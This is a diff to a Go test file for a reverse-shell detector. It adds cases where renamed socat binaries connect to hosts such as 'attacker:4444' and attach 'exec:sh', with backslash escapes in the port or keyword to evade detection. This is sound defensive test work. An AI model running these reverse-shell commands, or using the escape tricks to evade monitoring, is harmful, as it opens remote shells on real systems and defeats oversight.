@@ -499,6 +499,16 @@ func TestDetectReverseShells(t *testing.T) {
 		{name: "socat with escaped net and exec keywords", processes: []Process{{PID: 1, User: "1000", Command: `socat t\cp:attacker:4444 e\xec:sh`}}, wantCount: 1},
 		{name: "socat with an exec keyword escaped inside quotes", processes: []Process{argvProcess("socat", "socat", `u\dp:attacker:53`, `'e\xec:sh'`)}, wantCount: 1},
 		{name: "renamed socat with an escaped host byte", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.\1:4444`, "exec:sh")}, wantCount: 1},
+		// socat strips a backslash escape in the host and the port too, so a
+		// renamed one writing tcp:h:\p reaches the same endpoint as the bare
+		// form. A trailing backslash escapes the terminating NUL: socat reads
+		// on into the next argument or environment string, and a valid option
+		// there makes the address connect, so that form must alert too.
+		{name: "renamed socat with an escaped port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:127.0.0.1:\4455`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with an escaped byte inside the port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:4\444`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with an escaped named port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:\http`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with an escaped port inside quotes", processes: []Process{argvProcess("x", "/tmp/x", `tcp:127.0.0.1:"\4455"`, "exec:sh")}, wantCount: 1},
+		{name: "renamed socat with a trailing backslash on the port", processes: []Process{argvProcess("x", "/tmp/x", `tcp:10.0.0.1:4444\`, "exec:sh")}, wantCount: 1},
 		// An escaped keyword that is not a socat address keyword stays benign.
 		{name: "renamed binary with an escaped non-socat keyword", processes: []Process{argvProcess("x", "/tmp/x", `t\cpSocket:10.0.0.1:4444`, "exec:sh")}, wantCount: 0},
 		{name: "log text naming an escaped socat address", processes: []Process{argvProcess("logger", "logger", "system: worker started", `escaped t\cp:10.0.0.1:4444 in config`)}, wantCount: 0},
